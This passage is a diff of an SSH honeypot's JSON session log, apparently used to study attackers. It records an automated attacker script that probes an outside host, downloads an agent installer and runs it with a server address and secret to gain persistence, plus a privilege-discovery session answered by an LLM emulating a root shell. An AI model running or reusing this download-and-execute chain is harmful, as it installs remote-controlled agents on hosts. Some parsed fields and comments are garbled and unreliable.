+        "Command": "sh -c \u0027NZ_STATUS=\nNZ_REASON=\nQN=/etc/.qingnz/qingnz\nreport() {\n  printf \u0027\\\u0027\u0027NZ_STATUS=%s\\n\u0027\\\u0027\u0027 \u0022$1\u0022\n  [ -n \u0022${2:-}\u0022 ] \u0026\u0026 printf \u0027\\\u0027\u0027NZ_REASON=%s\\n\u0027\\\u0027\u0027 \u0022$2\u0022\n}\n\n# ---- 1. ??????????????? ----\nif [ -x \u0022$QN\u0022 ] || command -v qingnz \u003E/dev/null 2\u003E\u00261 || \\\n   [ -f /etc/systemd/system/qingnz.service ] || [ -x /etc/init.d/qingnz ]; then\n  report \u0022?????????\u0022\n  exit 0\nfi\n\n# ---- 2. ???????????? ----\nos=$(uname -s 2\u003E/dev/null)\n[ \u0022$os\u0022 = \u0022Linux\u0022 ] || { report \u0022????????????\u0022 \u0022??????????????????:$os\u0022; exit 0; }\narch=$(uname -m 2\u003E/dev/null)\ncase \u0022$arch\u0022 in\n  amd64|x86_64|i386|i686|aarch64|arm64|arm*|s390x|riscv64|mips|mipsel|mipsle|loongarch64) ;;\n  *) report \u0022????????????\u0022 \u0022??????????????????:$arch\u0022; exit 0 ;;\nesac\nif [ \u0022$(id -u)\u0022 != \u00220\u0022 ] \u0026\u0026 ! command -v sudo \u003E/dev/null 2\u003E\u00261; then\n  report \u0022????????????\u0022 \u0022???root??????sudo\u0022\n  exit 0\nfi\n\n# ---- 2.5 ???????????? ----\n# ???????????????0=??????1=?????????2=????????????????????????????????? curl/wget ????????????\n# ?????????????????????????????????????????? raw.xiaoy.de:443 ???????????????\n# DNS ?????????????????? SSH????????????????????????????????????????????????\nnet_probe() {\n  if command -v getent \u003E/dev/null 2\u003E\u00261; then\n    getent hosts raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n    nslookup raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v host \u003E/dev/null 2\u003E\u00261; then\n    host raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  fi\n  if command -v curl \u003E/dev/null 2\u003E\u00261; then\n    curl -fsS -o /dev/null --max-time 10 https://raw.xiaoy.de/ \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v wget \u003E/dev/null 2\u003E\u00261; then\n    wget -q -T 10 -O /dev/null https://raw.xiaoy.de/ \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v nc \u003E/dev/null 2\u003E\u00261; then\n    nc -w 5 -z raw.xiaoy.de 443 \u003E/dev/null 2\u003E\u00261 || return 1\n  else\n    return 2\n  fi\n  return 0\n}\n# ??????????????????????????????????????????????????????\ndns_ok=1\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n  getent hosts raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nelif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n  nslookup raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nelif command -v host \u003E/dev/null 2\u003E\u00261; then\n  host raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nfi\nif [ \u0022$dns_ok\u0022 = 0 ]; then\n  report \u0022?????????\u0022 \u0022??????????????????\u0022\n  exit 0\nfi\nnet_probe\nnprc=$?\nif [ \u0022$nprc\u0022 = 1 ]; then\n  report \u0022?????????\u0022 \u0022???????????? raw.xiaoy.de:443\u0022\n  exit 0\nfi\n\n# ---- 3. ??????????????????????????? ----\nmissing=\u0022\u0022\nfor d in unzip grep; do\n  command -v \u0022$d\u0022 \u003E/dev/null 2\u003E\u00261 || missing=\u0022$missing $d\u0022\ndone\nif ! command -v curl \u003E/dev/null 2\u003E\u00261 \u0026\u0026 ! command -v wget \u003E/dev/null 2\u003E\u00261; then\n  missing=\u0022$missing curl\u0022\nfi\nif [ -n \u0022$missing\u0022 ]; then\n  if command -v apt-get \u003E/dev/null 2\u003E\u00261; then\n    DEBIAN_FRONTEND=noninteractive apt-get update -qq \u003E/dev/null 2\u003E\u00261\n    DEBIAN_FRONTEND=noninteractive apt-get install -y -qq unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v dnf \u003E/dev/null 2\u003E\u00261; then\n    dnf install -y -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v yum \u003E/dev/null 2\u003E\u00261; then\n    yum install -y -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v apk \u003E/dev/null 2\u003E\u00261; then\n    apk add --no-cache -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v zypper \u003E/dev/null 2\u003E\u00261; then\n    zypper -nq install unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v pacman \u003E/dev/null 2\u003E\u00261; then\n    pacman -Sy --noconfirm --needed unzip curl grep \u003E/dev/null 2\u003E\u00261\n  else\n    report \u0022??????\u0022 \u0022????????????($missing )????????????????????????\u0022\n    exit 0\n  fi\n  still=\u0022\u0022\n  for d in unzip grep; do\n    command -v \u0022$d\u0022 \u003E/dev/null 2\u003E\u00261 || still=\u0022$still $d\u0022\n  done\n  if ! command -v curl \u003E/dev/null 2\u003E\u00261 \u0026\u0026 ! command -v wget \u003E/dev/null 2\u003E\u00261; then\n    still=\u0022$still curl/wget\u0022\n  fi\n  if [ -n \u0022$still\u0022 ]; then\n    # ???????????????????????????????????????????????????????????????/????????? SSH??????\n    # ????????????????????????????????????????????????????????????\n    net_probe\n    nprc=$?\n    if [ \u0022$nprc\u0022 = 1 ]; then\n      report \u0022?????????\u0022 \u0022?????????????????????($still )\u0022\n    elif [ \u0022$nprc\u0022 = 2 ]; then\n      report \u0022?????????\u0022 \u0022?????????????????????($still )\u0022\n    else\n      report \u0022??????\u0022 \u0022????????????????????????($still )\u0022\n    fi\n    exit 0\n  fi\nfi\n\n# ---- 3.5 ???????????????????????????????????? ----\n# ???????????? DNS ????????????????????? SSH?????????????????????????????????????????????????????????\n# ?????????????????????????????????????????????????????????????????????????????????????????????\nnet_probe\nnprc=$?\nif [ \u0022$nprc\u0022 = 1 ]; then\n  report \u0022?????????\u0022 \u0022???????????? raw.xiaoy.de:443\u0022\n  exit 0\nfi\n\n# ---- 4. ??????????????????????????? ----\ncd /tmp 2\u003E/dev/null || cd / || true\nrm -f qingnz.sh\nif command -v curl \u003E/dev/null 2\u003E\u00261; then\n  curl -L --max-time 60 -sS https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh -o qingnz.sh \u003E/dev/null 2\u003E\u00261\nelse\n  wget -q -T 60 -O qingnz.sh https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh \u003E/dev/null 2\u003E\u00261\nfi\nif [ ! -s qingnz.sh ]; then\n  # ????????????/???????????????????????? SSH?????????????????????????????????????????????\n  report \u0022?????????\u0022 \u0022????????????????????????\u0022\n  exit 0\nfi\nchmod \u002Bx qingnz.sh\n\nenv NZ_SERVER=nz.xiaoy.de:443 NZ_TLS=true NZ_CLIENT_SECRET=ZW3l4Yk1fHb3UhVhsm5NyEfcHMTcQA5h NZ_TEMPERATURE=true NZ_GH_PROXY=https://raw.xiaoy.de/ ./qingnz.sh \u003C /dev/null \u003E /tmp/qingnz_install.log 2\u003E\u00261\nrc=$?\nif [ \u0022$rc\u0022 -ne 0 ]; then\n  # ???????????????????????? release zip?????????????????????????????????????????????????????????\n  net_probe\n  nprc=$?\n  if [ \u0022$nprc\u0022 = 1 ]; then\n    report \u0022?????????\u0022 \u0022???????????????????????????\u0022\n  elif [ \u0022$nprc\u0022 = 2 ]; then\n    report \u0022?????????\u0022 \u0022???????????????????????????\u0022\n  else\n    report \u0022??????\u0022 \u0022?????????????????????$rc\u0022\n  fi\n  exit 0\nfi\n\n# ---- 5. ???????????? ----\nif [ -x \u0022$QN\u0022 ] || command -v qingnz \u003E/dev/null 2\u003E\u00261; then\n  report \u0022??????\u0022\nelse\n  report \u0022??????\u0022 \u0022???????????????????????????\u0022\nfi\nexit 0\n\u0027",
+        "Timestamp": "2026-12-31T20:10:04.8478814Z",
+        "CommandSequenceLatencyMs": 32,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 8,
+        "PersistenceVector": "systemd",
+        "PayloadUrls": [
+          "https://raw.xiaoy.de/",
+          "https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh"
+        ],
+        "EgressTargets": [
+          "-fsS",
+          "-q",
+          "-w",
+          "grep",
+          "-L"
+        ],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 1077,
+        "AssetValuePerceptionScore": 100,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-31T20:10:04.8722838Z",
+        "Response": "Input too long (max 4096 chars) - connection terminated.",
+        "ResponseDurationMs": 24,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": true,
+        "FailedCommand": true,
+        "LlmModel": "",
+        "ResponseSource": "input validation",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 1,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Persistence",
+          "Discovery"
+        ],
+        "MitreTechnique": "T1082 System Information Discovery",
+        "InferredObjective": "Profile host hardware capabilities, CPU cores, RAM, and distribution baseline"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution",
+      "Persistence",
+      "Command and Control",
+      "Discovery"
+    ],
+    "PayloadUrls": [
+      "https://raw.xiaoy.de/",
+      "https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh"
+    ],
+    "PersistenceVectors": [
+      "systemd"
+    ],
+    "RiskScore": 113
+  },
+  {
     "SessionId": "2dda2709c3ab44fd",
     "StartedAt": "2026-12-31T16:39:25.9737423Z",
     "EndedAt": "2026-12-31T16:39:28.3181242Z",
@@ -1561307,196 +1562035,6 @@
         "StandardErrorRatio": 0,
         "SemanticDrift": 0,
         "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution",
-          "Discovery"
-        ],
-        "MitreTechnique": "T1033 System Owner/User Discovery",
-        "InferredObjective": "Identify current user privileges, groups, and security context"
-      }
-    ],
-    "TacticsObserved": [
-      "Execution",
-      "Discovery"
-    ],
-    "PayloadUrls": [],
-    "PersistenceVectors": [],
-    "RiskScore": 32
-  },
-  {
-    "SessionId": "edc46f017fb64463",
-    "StartedAt": "2026-12-07T20:26:36.2343959Z",
-    "EndedAt": "2026-12-07T20:26:42.2743554Z",
-    "DurationSeconds": 6.04,
-    "RemoteEndpoint": "192.168.41.1:47369",
-    "RemoteIp": "192.168.41.1",
-    "Username": "root",
-    "ClientVersion": "SSH-2.0-OpenSSH_9.2p1 Debian-2\u002Bdeb12u10",
-    "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-    "AuthAccepted": true,
-    "AuthAttempts": [
-      {
-        "Username": "root",
-        "Password": "",
-        "AuthMethod": "password",
-        "ConnectionAttemptNumber": 20,
-        "Accepted": true,
-        "AcceptanceReason": "harvest_threshold",
-        "Timestamp": "2026-12-07T20:26:36.3244286Z"
-      }
-    ],
-    "Timeline": [
-      {
-        "Timestamp": "2026-12-07T20:26:36.2343959Z",
-        "Event": "session_start",
-        "Sequence": 1,
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "ClientVersion": "pending",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ConnectionAccepted"
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:36.3244286Z",
-        "Event": "auth_attempt",
-        "Sequence": 2,
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "Username": "root",
-          "AuthMethod": "password",
-          "Password": "",
-          "ConnectionAttemptNumber": 20,
-          "Accepted": true,
-          "AcceptanceReason": "harvest_threshold"
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:36.344835Z",
-        "Event": "shell_session_start",
-        "Sequence": 3,
-        "ChannelId": "cd81156f-2b44-4487-8ce8-1ada8d955185",
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "Username": "root",
-          "ClientVersion": "SSH-2.0-OpenSSH_9.2p1 Debian-2\u002Bdeb12u10",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 0.1104391,
-          "TimeToCompromiseMs": 110
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:36.3539141Z",
-        "Event": "command",
-        "Sequence": 4,
-        "ChannelId": "cd81156f-2b44-4487-8ce8-1ada8d955185",
-        "ExchangeId": "edc46f017fb64463:000001",
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "Username": "root",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "whoami; id; echo ---; sudo whoami 2\u003E\u00261; echo ---; sudo -n id 2\u003E\u00261",
-          "CommandSequenceLatencyMs": 9,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "DiscoveryDepthScore": 1,
-          "SemanticComplexity": 27,
-          "AssetValuePerceptionScore": 8,
-          "MitreAttackTechniques": [
-            "Execution",
-            "Discovery"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:42.263104Z",
-        "Event": "command_result",
-        "Sequence": 5,
-        "ChannelId": "cd81156f-2b44-4487-8ce8-1ada8d955185",
-        "ExchangeId": "edc46f017fb64463:000001",
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "Username": "root",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "whoami; id; echo ---; sudo whoami 2\u003E\u00261; echo ---; sudo -n id 2\u003E\u00261",
-          "Response": "root\r\nuid=0(root) gid=0(root) groups=0(root)\r\n---\r\nsudo: a terminal is required to read the password; either use the -S option to read from standard input or configure an askpass helper\r\nsudo: a password is required\r\n---\r\nsudo: a password is required",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 5908,
-          "PromptTokens": 3628,
-          "CompletionTokens": 170,
-          "TuringMultiplier": 1.18
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:42.2743554Z",
-        "Event": "session_end",
-        "Sequence": 6,
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "ClientVersion": "SSH-2.0-OpenSSH_9.2p1 Debian-2\u002Bdeb12u10",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "Disconnected",
-          "DurationSeconds": 6.0399596
-        }
-      },
-      {
-        "Timestamp": "2026-12-07T20:26:42.6427598Z",
-        "Event": "shell_session_end",
-        "Sequence": 1,
-        "ChannelId": "cd81156f-2b44-4487-8ce8-1ada8d955185",
-        "Data": {
-          "RemoteEndpoint": "192.168.41.1:47369",
-          "Username": "root",
-          "ClientVersion": "SSH-2.0-OpenSSH_9.2p1 Debian-2\u002Bdeb12u10",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 6.4083644
-        }
-      }
-    ],
-    "ShellOpened": true,
-    "TimeToCompromiseMs": 110,
-    "CommandCount": 1,
-    "Commands": [
-      {
-        "Sequence": 4,
-        "ChannelId": "cd81156f-2b44-4487-8ce8-1ada8d955185",
-        "ExchangeId": "edc46f017fb64463:000001",
-        "MessageNumber": 1,
-        "ShellMessageNumber": 1,
-        "Command": "whoami; id; echo ---; sudo whoami 2\u003E\u00261; echo ---; sudo -n id 2\u003E\u00261",
-        "Timestamp": "2026-12-07T20:26:36.3539141Z",
-        "CommandSequenceLatencyMs": 9,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 1,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 27,
-        "AssetValuePerceptionScore": 8,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-12-07T20:26:42.263104Z",
-        "Response": "root\r\nuid=0(root) gid=0(root) groups=0(root)\r\n---\r\nsudo: a terminal is required to read the password; either use the -S option to read from standard input or configure an askpass helper\r\nsudo: a password is required\r\n---\r\nsudo: a password is required",
-        "ResponseDurationMs": 5908,
-        "PromptTokens": 3628,
-        "CompletionTokens": 170,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 1.18,
         "MitreAttackTechniques": [
           "Execution",
           "Discovery"
